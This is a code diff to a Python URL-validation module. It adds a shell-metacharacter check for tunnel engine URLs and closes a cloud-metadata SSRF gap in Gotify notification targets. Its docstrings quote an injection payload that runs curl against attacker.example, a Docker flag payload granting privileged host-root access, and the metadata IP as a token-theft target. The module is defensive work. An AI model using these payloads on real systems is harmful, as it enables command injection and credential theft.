@@ -49,6 +49,7 @@ stored string rather than in DNS, and stays a save-time refusal.
 from __future__ import annotations
 
 import ipaddress
+import re
 import socket
 from dataclasses import dataclass
 from urllib.parse import urlparse
@@ -301,6 +302,55 @@ def validate_engine_url(url: str, *, allow_private: bool = True) -> EngineUrlVer
     return EngineUrlVerdict(scheme=parsed.scheme, host=host, public=public)
 
 
+# What a string destined for a pasted command may not contain (#951): whitespace, the quoting and
+# expansion characters a shell acts on, and the control bytes a terminal obeys rather than displays.
+# These are the characters that end a quoted argument or begin a new flag. Named rather than inlined
+# because two artifacts are built this way and must agree on the set: the tunnel agent's `docker run`
+# (`validate_tunnel_engine_url` below), and the client-config snippets, whose Claude Code card prints
+# `export ANTHROPIC_BASE_URL=<base>` with no quotes around it (#952).
+URL_SHELL_UNSAFE = re.compile(r"[\s\"'`$\\;|&<>()\x00-\x1f\x7f]")
+
+
+def validate_tunnel_engine_url(url: str) -> None:
+    """Shape-check a **tunnel** server's engine URL (#951). Raises :class:`ValueError`.
+
+    This router never dials that string: the agent on the inference host does, so loopback is the normal
+    value and :func:`validate_engine_url` — whose whole job is what *this process* may connect to — has
+    nothing to say about it. Validation therefore ran only on direct rows, and the review found both a
+    quote-breakout payload (`http://127.0.0.1:8000" ; curl https://attacker.example/x #`) and a
+    Docker-flag payload (`x" --privileged -v /:/host "`) accepted for a tunnel row.
+
+    So this asks shape questions only: an http(s) URL with a host, no credentials (#275's rule, which has
+    no excuse on a row this router never dials either), something httpx could parse if it ever were dialled
+    (#260), and none of the characters a shell would act on. **No DNS lookup** — the answer belongs to the
+    inference host, and resolving it here would also put a name the caller controls through this machine's
+    resolver for a URL this machine never connects to.
+
+    A row written before this guard existed is left alone: the agent dials whatever it was given, and
+    re-saving is what brings the row into shape, exactly as the direct guard above grandfathers.
+    """
+    parsed = urlparse(url)
+    if parsed.scheme not in ("http", "https"):
+        raise ValueError(
+            f"engine_url scheme must be http or https (got {parsed.scheme or 'none'})"
+        )
+    if parsed.username or parsed.password:
+        raise ValueError(
+            "engine_url must not carry credentials; set an engine API key instead"
+        )
+    if not parsed.hostname:
+        raise ValueError("engine_url must include a host")
+    if URL_SHELL_UNSAFE.search(url):
+        raise ValueError(
+            "engine_url must not contain whitespace, quotes or shell metacharacters: this value is "
+            "written into the agent command an operator copies off the page and pastes into a shell"
+        )
+    try:
+        httpx.URL(url)
+    except httpx.InvalidURL as exc:
+        raise ValueError(f"engine_url is not a URL the agent can dial: {exc}") from exc
+
+
 def policy_violation(url: str) -> str | None:
     """#277: does this stored URL break **the private-address switch**, and on which address?
 
@@ -337,7 +387,7 @@ def policy_violation(url: str) -> str | None:
     return None
 
 
-def notification_target_verdict(url: str) -> str | None:
+def notification_target_verdict(url: str, *, refuse_unresolved: bool = True) -> str | None:
     """#683: why this account-written notification target cannot be dialled, or None when it can.
 
     The narrowest of the three questions this module answers, and the one whose **author** changed.
@@ -359,6 +409,15 @@ def notification_target_verdict(url: str) -> str | None:
     a target saved with a typo'd host delivers nothing and looks healthy, so the door that accepts the
     string says so while the person is still looking at the form. The lookup runs on a settings write,
     like the save-time engine guard, and never on the dial path.
+
+    ``refuse_unresolved`` is False for the deployment-wide Gotify URL (#955), where that same question
+    is already answered elsewhere and answered better: `notify/providers.py`'s `gotify_url_problems`
+    names a target that cannot be reached on the card and on the save that wrote it, deliberately as a
+    warning rather than a refusal, because a Gotify container whose DNS arrives late is an ordinary
+    deployment. Making it a refusal here would refuse an unrelated Save on a transient lookup failure.
+    The always-blocked tier is refused either way: the review's M5 finding was that this URL was never
+    passed through this function, so `http://169.254.169.254/` was a legal Gotify target for anyone
+    holding an admin token, and `send_gotify_message` would post the stored app token there.
     """
     parsed = urlparse(url)
     if parsed.scheme not in ("http", "https") or parsed.username or parsed.password:
@@ -370,8 +429,12 @@ def notification_target_verdict(url: str) -> str | None:
     try:
         infos = socket.getaddrinfo(host, port, proto=socket.IPPROTO_TCP)
     except socket.gaierror as exc:
+        if not refuse_unresolved:
+            return None
         return f"the host {host} does not resolve ({exc.strerror or 'lookup failed'}), so nothing could be delivered to it"
     if not infos:
+        if not refuse_unresolved:
+            return None
         return f"the host {host} does not resolve, so nothing could be delivered to it"
     for info in infos:
         ip = ipaddress.ip_address(info[4][0])
